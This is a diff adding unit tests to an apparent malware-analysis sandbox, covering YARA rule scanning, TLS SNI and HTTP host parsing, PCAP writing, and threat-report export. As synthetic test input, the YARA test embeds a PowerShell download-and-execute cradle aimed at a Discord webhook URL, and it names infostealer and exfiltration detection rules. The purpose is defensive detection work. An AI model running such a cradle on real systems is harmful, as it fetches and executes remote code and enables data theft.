@@ -644,6 +644,180 @@ class VoidBoxTestSuite(unittest.TestCase):
         self.assertIn("T1059.001", prompt)
         self.assertIn("198[.]51[.]100[.]42", prompt)
 
+    def test_yara_engine_builtin_and_custom_hex_rules(self) -> None:
+        from voidbox.core.yara_engine import YaraEngine
+
+        custom_dir = Path(self._temp_dir.name) / "yara_custom"
+        custom_dir.mkdir(parents=True, exist_ok=True)
+        (custom_dir / "custom_test.yar").write_text(
+            (
+                "rule Custom_Hex_And_Wide {\n"
+                "  meta:\n"
+                '    description = "Detects synthetic PE header + marker"\n'
+                '    mitre = "T1027"\n'
+                '    severity = "HIGH"\n'
+                "  strings:\n"
+                "    $mz = { 4D 5A ?? 00 }\n"
+                '    $tok = "VOIDBOX_SYNTH_MARKER" ascii wide nocase\n'
+                "  condition:\n"
+                "    $mz and $tok and filesize < 1MB\n"
+                "}\n"
+            ),
+            encoding="utf-8",
+        )
+
+        engine = YaraEngine(extra_dirs=[custom_dir], force_builtin=True)
+        self.assertGreaterEqual(engine.rule_count, 7)
+
+        clean_hits = engine.scan_bytes(b"hello normal readme text", target="readme.txt", source_type="file")
+        self.assertEqual(clean_hits, [])
+
+        mal_buf = (
+            b"MZ\x90\x00"
+            + b"Invoke-Expression (New-Object Net.WebClient).DownloadString('https://discord.com/api/webhooks/1/2') "
+            + "voidbox_synth_marker".encode("utf-16le")
+        )
+        hits = {m.rule_name: m for m in engine.scan_bytes(mal_buf, target="drop.bin", source_type="file")}
+        self.assertIn("VoidBox_PowerShell_DownloadCradle", hits)
+        self.assertIn("VoidBox_Webhook_Exfiltration", hits)
+        self.assertIn("Custom_Hex_And_Wide", hits)
+        self.assertEqual(hits["VoidBox_PowerShell_DownloadCradle"].mitre_id, "T1059.001")
+
+    def test_tls_sni_http_host_and_pcap_lite_writer(self) -> None:
+        import socket
+        import struct
+
+        from voidbox.monitors.tls_sni_monitor import (
+            PcapLiteWriter,
+            parse_http_host_header,
+            parse_ipv4_tcp_packet,
+            parse_tls_client_hello_sni,
+        )
+
+        # Build a valid synthetic TLS ClientHello containing SNI "c2-node.example.org"
+        host_bytes = b"c2-node.example.org"
+        sni_entry = struct.pack("!BH", 0, len(host_bytes)) + host_bytes
+        sni_list = struct.pack("!H", len(sni_entry)) + sni_entry
+        sni_ext = struct.pack("!HH", 0x0000, len(sni_list)) + sni_list
+        exts = struct.pack("!H", len(sni_ext)) + sni_ext
+        ch_body = (
+            b"\x03\x03"
+            + b"\x11" * 32
+            + b"\x00"
+            + struct.pack("!HH", 2, 0x1301)
+            + b"\x01\x00"
+            + exts
+        )
+        handshake = b"\x01" + len(ch_body).to_bytes(3, "big") + ch_body
+        tls_record = b"\x16\x03\x01" + struct.pack("!H", len(handshake)) + handshake
+
+        self.assertEqual(parse_tls_client_hello_sni(tls_record), "c2-node.example.org")
+        self.assertIsNone(parse_tls_client_hello_sni(b"not tls data"))
+
+        http_req = b"GET /beacon?id=42 HTTP/1.1\r\nHost: drop.example.net\r\nUser-Agent: curl\r\n\r\n"
+        self.assertEqual(parse_http_host_header(http_req), ("drop.example.net", "/beacon?id=42"))
+
+        # Wrap TLS payload in a minimal IPv4 + TCP packet and verify parser + PCAP-Lite writer
+        ip_hdr = struct.pack(
+            "!BBHHHBBH4s4s",
+            0x45,
+            0,
+            20 + 20 + len(tls_record),
+            1,
+            0,
+            64,
+            6,
+            0,
+            socket.inet_aton("10.0.0.5"),
+            socket.inet_aton("198.51.100.77"),
+        )
+        tcp_hdr = struct.pack("!HHIIBBHHH", 51234, 443, 1, 0, (5 << 4), 0x18, 65535, 0, 0)
+        raw_pkt = ip_hdr + tcp_hdr + tls_record
+
+        parsed = parse_ipv4_tcp_packet(raw_pkt)
+        self.assertIsNotNone(parsed)
+        assert parsed is not None
+        self.assertEqual(parsed[0], "10.0.0.5")
+        self.assertEqual(parsed[2], "198.51.100.77")
+        self.assertEqual(parsed[3], 443)
+        self.assertEqual(parse_tls_client_hello_sni(parsed[5]), "c2-node.example.org")
+
+        pcap_file = Path(self._temp_dir.name) / "capture_lite.pcap"
+        writer = PcapLiteWriter(pcap_file)
+        self.assertTrue(writer.open())
+        self.assertTrue(writer.write_packet(raw_pkt, timestamp=1700000000.5))
+        writer.close()
+        self.assertEqual(writer.packets_written, 1)
+
+        raw_pcap = pcap_file.read_bytes()
+        magic, vmaj, vmin, _tz, _sf, _snap, linktype = struct.unpack_from("<IHHiIII", raw_pcap, 0)
+        self.assertEqual(magic, 0xA1B2C3D4)
+        self.assertEqual((vmaj, vmin), (2, 4))
+        self.assertEqual(linktype, 101)
+
+    def test_v12_yara_heuristic_and_exporter_sections(self) -> None:
+        from voidbox.core.exporter import build_ai_markdown_report, extract_defanged_iocs
+        from voidbox.core.models import SessionSummary
+
+        bus = EventBus()
+        engine = HeuristicEngine(bus)
+        engine.set_initial_running_good(0.0)
+        ev = bus.emit(
+            EventCategory.MEMORY,
+            Severity.CRITICAL,
+            "YARA_MATCH",
+            "YARA [file] matched VoidBox_Infostealer_Browser_Targets",
+            target=r"C:\Temp\stealer.exe",
+            details={
+                "rule_name": "VoidBox_Infostealer_Browser_Targets",
+                "source_type": "file",
+                "severity": "CRITICAL",
+                "mitre_id": "T1555.003",
+                "matched_strings": ["$b1", "$b4", "$b6"],
+            },
+        )
+        engine.evaluate_event(ev)
+        hits = {h.rule_id for h in engine.get_hits()}
+        self.assertIn("DANG_YARA_MATCH", hits)
+        self.assertEqual(engine.get_status(), VerdictStatus.DANGEROUS)
+
+        summary = SessionSummary(
+            session_id="voidbox_test_v12",
+            started_iso="2026-11-30T22:00:00Z",
+            final_verdict=VerdictStatus.DANGEROUS,
+            final_score=55,
+            yara_matches=[
+                {
+                    "rule_name": "VoidBox_Infostealer_Browser_Targets",
+                    "source_type": "file",
+                    "severity": "CRITICAL",
+                    "mitre_id": "T1555.003",
+                    "mitre_tactic": "Credential Access",
+                    "target": r"C:\Temp\stealer.exe",
+                    "matched_strings": ["$b1", "$b4", "$b6"],
+                }
+            ],
+            tls_sni_records=[
+                {
+                    "sni": "c2-node.example.org",
+                    "remote_ip": "198.51.100.77",
+                    "remote_port": 443,
+                    "protocol": "TLS",
+                }
+            ],
+            pcap_path=r"C:\SandboxShare\Reports\voidbox_test_v12\capture_lite.pcap",
+        )
+        iocs = extract_defanged_iocs(summary)
+        self.assertIn("c2-node[.]example[.]org", iocs["domains"])
+        self.assertIn("198[.]51[.]100[.]77", iocs["ips"])
+
+        md = build_ai_markdown_report(summary)
+        self.assertIn("T1555.003", md)
+        self.assertIn("## 13. YARA Rule Matches", md)
+        self.assertIn("VoidBox_Infostealer_Browser_Targets", md)
+        self.assertIn("c2-node[.]example[.]org", md)
+        self.assertIn("capture_lite.pcap", md)
+
 
 if __name__ == "__main__":
     unittest.main()
